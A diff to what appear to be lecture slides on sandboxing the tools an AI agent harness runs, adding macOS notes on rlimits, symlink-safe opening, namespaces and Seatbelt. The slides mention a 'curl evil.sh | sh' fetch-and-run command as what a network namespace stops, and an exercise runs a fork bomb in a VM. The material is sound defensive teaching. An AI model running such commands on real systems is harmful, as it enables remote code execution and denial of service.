@@ -435,6 +435,8 @@ grade lab 12
 ✅ final answer: the workspace has one notes file with 3 lines
 ```
 
+🍎 Everything builds and runs on **macOS** too (`make` uses clang there). Where Linux and macOS differ, the slides say so with 🍎.
+
 ---
 
 # 😴 Act 0: The Lazy Harness
@@ -618,7 +620,7 @@ static void child_setup(char *const argv[], const limits_t *lim, int out_fd) {
 }
 ```
 
-The pipe was made with `pipe2(p, O_CLOEXEC)`: the *next* tool we start will not inherit this tool's pipe by accident.
+Both pipe ends get `FD_CLOEXEC` (`fcntl`), so the *next* tool we start does not inherit this tool's pipe by accident. Linux can do it in one call with `pipe2(p, O_CLOEXEC)`; 🍎 macOS has no `pipe2`.
 
 ---
 
@@ -794,6 +796,7 @@ setrlimit(RLIMIT_CPU, &rl);    // in the child, before exec: inherited by the to
 | `RLIMIT_CORE` | no core dump bigger than this | core files filling disk |
 
 - `ulimit -a` in your shell shows the same table: `ulimit` is `setrlimit` in a builtin.
+- 🍎 macOS: `RLIMIT_CPU` works (you will see `SIGXCPU`), but `RLIMIT_AS` is accepted and **not enforced**. That is why `hog` stops itself at 512 MB: `got 512 MB: the memory limit is NOT enforced here`.
 - ⚠️ Limits are **per process** (and `NPROC` is per **user**, ignored for root). A tool that forks 100 children gets 100 × the memory.
 - For a **group** of processes Linux has **cgroups** (`memory.max`, `cpu.max`, `pids.max`). Containers are built on them. Try: `systemd-run --user --scope -p MemoryMax=200M ./hog`.
 
@@ -880,6 +883,7 @@ $ ./safe_open
 
 - `O_NOFOLLOW` only refuses a symlink in the **last** part of the path: `evil/hostname` passes.
 - `openat2` (Linux ≥ 5.6) checks **every step** while it opens, in the kernel: no race.
+- 🍎 macOS has no `openat2`. `safe_open` uses `O_NOFOLLOW_ANY` (macOS 11+) there: it refuses a symlink in **any** part of the path, so `evil/hostname` is refused, but `../safe_open.c` still opens. 😱
 - ⚠️ But our harness runs `cat`, and `cat` uses plain `open()`. The harness cannot change how the tool opens files... ➜ next slide.
 
 ---
@@ -896,7 +900,7 @@ $ ./safe_open
 
 # 🌐 Defense in Depth: Try a Namespace
 
-A **network namespace** gives a process its own, empty network stack:
+A **network namespace** gives a process its own, empty network stack (🐧 Linux only):
 
 ```console
 $ unshare -rn sh -c 'cat /proc/net/dev'     # -r: fake root, -n: new net namespace
@@ -908,6 +912,7 @@ Inter-|   Receive  ...
 - `curl evil.sh | sh` now fails: there is no network to fetch from.
 - Mount, PID and user namespaces + cgroups = a **container**. Docker is "just" these syscalls, done carefully.
 - **seccomp** filters which system calls a process may make at all; **Landlock** lets an unprivileged process restrict which files *it and its children* can open. Both are set between `fork` and `exec`, just like `setrlimit`.
+- 🍎 macOS has no namespaces. Its sandbox is **Seatbelt**, which the harnesses above use through `sandbox-exec` (old and officially deprecated, but still there): `sandbox-exec -p '(version 1)(allow default)(deny network*)' curl https://example.com` fails.
 
 ---
 
@@ -1091,7 +1096,7 @@ own process group, deadline, capped output, `waitpid`, sweep. 🔗 Use it, don't
 # 🏋️ Exercises
 
 1. ✂️ Keep the **head and the tail** of the output (e.g. 256 + 256 bytes) with `[... N bytes skipped ...]` in the middle.
-2. 🪪 Replace the `waitpid(WNOHANG)` + `nanosleep` loop with `pidfd_open()` + `poll()` on **both** the pipe and the pidfd: no more busy waiting.
+2. 🪪 Replace the `waitpid(WNOHANG)` + `nanosleep` loop with `pidfd_open()` + `poll()` on **both** the pipe and the pidfd: no more busy waiting. (🍎 on macOS: `kqueue` with `EVFILT_PROC`.)
 3. 📂 Add a built-in `read_file` tool that opens with `openat2(RESOLVE_BENEATH)` instead of running `cat`.
 4. 🙋 Write a hook that asks a human: print the command on `/dev/tty` and wait for `y`/`n` (with a timeout!).
 5. 💣 *(in a VM only!)* Add `RLIMIT_NPROC` as a normal user and run a fork bomb through the harness.
